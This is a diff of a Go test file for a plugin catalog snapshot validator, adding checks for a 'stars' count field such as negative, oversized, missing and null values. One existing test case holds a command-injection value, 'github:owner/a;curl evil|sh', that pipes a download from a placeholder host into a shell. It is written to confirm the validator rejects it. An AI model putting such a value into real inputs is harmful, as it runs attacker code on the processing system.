@@ -24,6 +24,7 @@ func validCatalog() Catalog {
 func TestSnapshotRoundTrip(t *testing.T) {
 	original := validCatalog()
 	original.Partial = true
+	original.Plugins[0].Stars = 1234
 	original.Plugins[0].OS = []string{"darwin", "linux"}
 	original.Plugins[0].Description = "<b>bold</b> & more"
 	original.Plugins[1].Description = ""
@@ -55,6 +56,8 @@ func TestSnapshotRejectsInvalidCatalogs(t *testing.T) {
 		"unsorted":             func(value *Catalog) { slices.Reverse(value.Plugins) },
 		"duplicate":            func(value *Catalog) { value.Plugins[1] = value.Plugins[0] },
 		"command injection":    func(value *Catalog) { value.Plugins[1].Source = "github:owner/a;curl evil|sh" },
+		"negative stars":       func(value *Catalog) { value.Plugins[0].Stars = -1 },
+		"unsafe stars":         func(value *Catalog) { value.Plugins[0].Stars = maxStars + 1 },
 		"zero repository id":   func(value *Catalog) { value.Plugins[0].RepositoryID = "042" },
 		"long repository name": func(value *Catalog) { value.Plugins[1].Source = "github:owner/" + strings.Repeat("z", 101) },
 		"uppercase commit":     func(value *Catalog) { value.Plugins[0].Commit = strings.Repeat("A", 40) },
@@ -95,6 +98,8 @@ func TestSnapshotRejectsNonCanonicalDocuments(t *testing.T) {
 		t.Fatal(err)
 	}
 	for name, document := range map[string][]byte{
+		"missing stars":   bytes.Replace(canonical, []byte(`"stars":0,`), nil, 1),
+		"null stars":      bytes.Replace(canonical, []byte(`"stars":0`), []byte(`"stars":null`), 1),
 		"missing partial": bytes.Replace(canonical, []byte(`"partial":false,`), nil, 1),
 		"malformed":       []byte("{"),
 		"unsupported":     bytes.Replace(canonical, []byte(`"schema_version":1`), []byte(`"schema_version":2`), 1),
